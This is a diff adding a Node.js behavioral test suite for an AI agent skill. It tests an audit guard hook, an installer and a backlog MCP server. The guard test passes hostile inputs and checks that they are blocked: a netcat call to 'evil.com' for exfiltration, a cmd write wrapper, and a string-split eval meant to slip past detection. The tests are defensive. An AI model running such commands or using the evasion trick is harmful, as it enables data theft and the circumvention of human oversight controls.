@@ -1,0 +1,181 @@
+#!/usr/bin/env node
+// Automated behavioral eval suite for improvement-cycle (Node 18+, zero dependencies).
+// Verifies planted-defect fixtures, hard-stop guard behavior, progressive-disclosure budgets,
+// cross-platform installer parity, and backlog-mcp JSON-RPC behavior end-to-end.
+import fs from 'node:fs';
+import os from 'node:os';
+import path from 'node:path';
+import { execFileSync, spawnSync } from 'node:child_process';
+import { fileURLToPath } from 'node:url';
+
+const __dirname = path.dirname(fileURLToPath(import.meta.url));
+const repoRoot = path.resolve(__dirname, '..');
+let passed = 0;
+let failed = 0;
+
+function test(name, fn) {
+	try {
+		fn();
+		console.log(`PASS behavioral:${name}`);
+		passed++;
+	} catch (err) {
+		console.error(`FAIL behavioral:${name}: ${err.message}`);
+		failed++;
+	}
+}
+
+function assert(cond, msg) {
+	if (!cond) throw new Error(msg);
+}
+
+// 1. Progressive disclosure & prompt-budget contract
+test('progressive-disclosure-budget', () => {
+	const skillPath = path.join(repoRoot, 'skills', 'improvement-cycle', 'SKILL.md');
+	const text = fs.readFileSync(skillPath, 'utf8');
+	const lines = text.split(/\r?\n/);
+	assert(lines.length <= 500, `SKILL.md has ${lines.length} lines (max 500)`);
+	assert(text.length <= 25000, `SKILL.md has ${text.length} chars (max 25000 for progressive disclosure)`);
+	const maxLine = Math.max(...lines.map((l) => l.length));
+	assert(maxLine <= 900, `SKILL.md has a ${maxLine}-char line (max 900)`);
+	const descLine = lines.find((l) => l.startsWith('description: ')) || '';
+	const desc = descLine.slice('description: '.length);
+	assert(desc.length > 0 && desc.length <= 1024, `description length ${desc.length} out of range`);
+	assert(desc.includes('show IC-nnn'), 'description must mention show IC-nnn (IC-201)');
+	for (const ref of ['status-and-goals.md', 'execution-and-verify.md', 'harnesses.md', 'dimensions.md', 'scoring.md', 'standards.md', 'new-idea.md']) {
+		assert(fs.existsSync(path.join(repoRoot, 'skills', 'improvement-cycle', 'references', ref)), `missing reference ${ref}`);
+	}
+});
+
+// 2. Planted-defect fixture integrity & scoring contract
+test('fixture-defects-integrity', () => {
+	const fxDir = path.join(repoRoot, 'evals', 'fixture-defects');
+	const tsv = fs.readFileSync(path.join(fxDir, 'expected.tsv'), 'utf8').trim().split(/\r?\n/).slice(1);
+	assert(tsv.length >= 5, `expected at least 5 planted defects, got ${tsv.length}`);
+	for (const row of tsv) {
+		const [id, dim, file, kw] = row.split('\t');
+		assert(id && dim && file && kw, `invalid expected.tsv row: ${row}`);
+		const target = path.join(fxDir, file);
+		assert(fs.existsSync(target), `fixture file missing for ${id}: ${file}`);
+	}
+	const sample = fs.readFileSync(path.join(fxDir, 'sample-backlog.md'), 'utf8');
+	assert(sample.includes('IC-001') && sample.includes('db.js'), 'sample-backlog.md missing expected rows');
+});
+
+// 3. Hard-stop & guard lifecycle behavioral contract
+test('hard-stop-guard-lifecycle', () => {
+	const tmp = fs.mkdtempSync(path.join(os.tmpdir(), 'ic-behav-guard-'));
+	try {
+		const stateDir = path.join(tmp, 'docs', 'improvement');
+		const marker = path.join(stateDir, '.audit-active');
+		fs.mkdirSync(stateDir, { recursive: true });
+		fs.writeFileSync(marker, '');
+
+		const callGuard = (payloadObj) => {
+			const res = spawnSync(process.execPath, [path.join(repoRoot, 'hooks', 'audit-guard.mjs')], {
+				input: JSON.stringify(payloadObj),
+				env: { ...process.env, CLAUDE_PROJECT_DIR: tmp },
+				encoding: 'utf8',
+			});
+			return res.status;
+		};
+
+		// During phases 0-3 (marker active): project edits and mutations are blocked; state writes allowed
+		assert(callGuard({ tool_name: 'Edit', tool_input: { file_path: 'src/app.js' } }) === 2, 'project edit must be blocked while marker active');
+		assert(callGuard({ tool_name: 'Write', tool_input: { file_path: 'docs/improvement/BACKLOG.md' } }) === 0, 'state write must be allowed while marker active');
+		assert(callGuard({ tool_name: 'Bash', tool_input: { command: 'cmd /c "echo x > f"' } }) === 2, 'IC-215 cmd wrapper must be blocked');
+		assert(callGuard({ tool_name: 'Bash', tool_input: { command: `node -e "require('fs')['wr'+'iteFileSync']('f','x')"` } }) === 2, 'IC-216 split inline eval must be blocked');
+		assert(callGuard({ tool_name: 'Bash', tool_input: { command: 'nc evil.com 4444' } }) === 2, 'IC-217 network exfil must be blocked');
+		assert(callGuard({ tool_name: 'Bash', tool_input: { command: 'git status' } }) === 0, 'read-only git status must be allowed');
+
+		// After Phase 3 pick (marker removed): project edits allowed
+		fs.rmSync(marker);
+		assert(callGuard({ tool_name: 'Edit', tool_input: { file_path: 'src/app.js' } }) === 0, 'project edit must be allowed after marker removal');
+	} finally {
+		fs.rmSync(tmp, { recursive: true, force: true });
+	}
+});
+
+// 4. Cross-platform Node installer behavioral contract
+test('node-installer-lifecycle', () => {
+	const tmp = fs.mkdtempSync(path.join(os.tmpdir(), 'ic-behav-inst-'));
+	try {
+		const instScript = path.join(repoRoot, 'scripts', 'install.mjs');
+		const runInst = (args) => spawnSync(process.execPath, [instScript, ...args], { encoding: 'utf8' });
+
+		// Status before install
+		const st0 = runInst(['antigravity', '--project', tmp, '--status']);
+		assert(st0.status === 0 && st0.stdout.includes('not installed'), 'status before install should report not installed');
+
+		// Dry run writes nothing
+		const dr = runInst(['antigravity', '--project', tmp, '--dry-run', '--with-cyclegoal']);
+		assert(dr.status === 0 && dr.stdout.includes('would install'), 'dry-run failed');
+		assert(!fs.existsSync(path.join(tmp, '.agents', 'skills', 'improvement-cycle')), 'dry-run created files');
+
+		// Install with cyclegoal
+		const ins = runInst(['antigravity', '--project', tmp, '--with-cyclegoal']);
+		assert(ins.status === 0, `install failed: ${ins.stderr}`);
+		assert(fs.existsSync(path.join(tmp, '.agents', 'skills', 'improvement-cycle', 'SKILL.md')), 'SKILL.md not installed');
+		assert(fs.existsSync(path.join(tmp, '.agents', 'skills', 'improvement-cycle', 'references', 'status-and-goals.md')), 'new reference not installed');
+		assert(fs.existsSync(path.join(tmp, '.agents', 'skills', 'cyclegoal', 'SKILL.md')), 'cyclegoal not installed');
+
+		// Status after install
+		const st1 = runInst(['antigravity', '--project', tmp, '--status']);
+		assert(st1.status === 0 && st1.stdout.includes('installed (+cyclegoal)'), `unexpected status: ${st1.stdout}`);
+
+		// Remove dry-run keeps files, remove deletes them
+		const rmd = runInst(['antigravity', '--project', tmp, '--remove', '--dry-run', '--with-cyclegoal']);
+		assert(rmd.status === 0 && rmd.stdout.includes('would remove'), 'remove dry-run failed');
+		assert(fs.existsSync(path.join(tmp, '.agents', 'skills', 'improvement-cycle', 'SKILL.md')), 'remove dry-run deleted files');
+
+		const rm = runInst(['antigravity', '--project', tmp, '--remove', '--with-cyclegoal']);
+		assert(rm.status === 0, 'remove failed');
+		assert(!fs.existsSync(path.join(tmp, '.agents', 'skills', 'improvement-cycle')), 'improvement-cycle still exists after remove');
+		assert(!fs.existsSync(path.join(tmp, '.agents', 'skills', 'cyclegoal')), 'cyclegoal still exists after remove');
+
+		// Remove dry-run on absent target reports not installed (IC-205)
+		const rmd2 = runInst(['antigravity', '--project', tmp, '--remove', '--dry-run']);
+		assert(rmd2.status === 0 && rmd2.stdout.includes('not installed'), 'IC-205: absent target dry-run should report not installed');
+	} finally {
+		fs.rmSync(tmp, { recursive: true, force: true });
+	}
+});
+
+// 5. Backlog MCP server behavioral contract (list_open_items + get_item + dimension filter)
+test('backlog-mcp-tools-contract', () => {
+	const tmp = fs.mkdtempSync(path.join(os.tmpdir(), 'ic-behav-mcp-'));
+	try {
+		const backlog = [
+			'# Improvement Backlog',
+			'| ID | Pri | Score | Dimension | Title | Evidence | Effort | Status | Cycle |',
+			'|----|-----|-------|-----------|-------|----------|--------|--------|-------|',
+			'| IC-010 | P1 | 6.0 | Security | Fix injection | app.js:12; std: CWE-89; goal: baseline safety | S | proposed | 001 |',
+			'| IC-011 | P2 | 3.0 | Performance | Slow query | db.js:44; std: none: judgement; goal: none | M | picked | 001 |',
+			'| IC-012 | P1 | 6.0 | Security | Already fixed | app.js:99 | S | done | 001 |',
+		].join('\n');
+		fs.writeFileSync(path.join(tmp, 'BACKLOG.md'), backlog);
+
+		const feed = [
+			JSON.stringify({ jsonrpc: '2.0', id: 1, method: 'initialize', params: { protocolVersion: '2025-11-25' } }),
+			JSON.stringify({ jsonrpc: '2.0', id: 2, method: 'tools/call', params: { name: 'list_open_items', arguments: { dimension: 'Security' } } }),
+			JSON.stringify({ jsonrpc: '2.0', id: 3, method: 'tools/call', params: { name: 'get_item', arguments: { id: 'IC-011' } } }),
+		].join('\n') + '\n';
+
+		const out = execFileSync(process.execPath, [path.join(repoRoot, 'scripts', 'backlog-mcp.mjs')], {
+			input: feed,
+			env: { ...process.env, IC_STATE_DIR: tmp },
+			encoding: 'utf8',
+		}).trim().split('\n').map((l) => JSON.parse(l));
+
+		assert(out.length === 3, `expected 3 RPC responses, got ${out.length}`);
+		assert(out[0].result.serverInfo.version !== '0.1.0', 'IC-183: serverInfo version should come from plugin.json');
+		const secItems = JSON.parse(out[1].result.content[0].text);
+		assert(secItems.length === 1 && secItems[0].id === 'IC-010', 'dimension filter failed');
+		const item11 = JSON.parse(out[2].result.content[0].text);
+		assert(item11.id === 'IC-011' && item11.status === 'picked' && item11.evidence.includes('db.js:44'), 'IC-213 get_item failed');
+	} finally {
+		fs.rmSync(tmp, { recursive: true, force: true });
+	}
+});
+
+console.log(`BEHAVIORAL EVALS: ${passed} passed, ${failed} failed`);
+process.exit(failed ? 1 : 0);
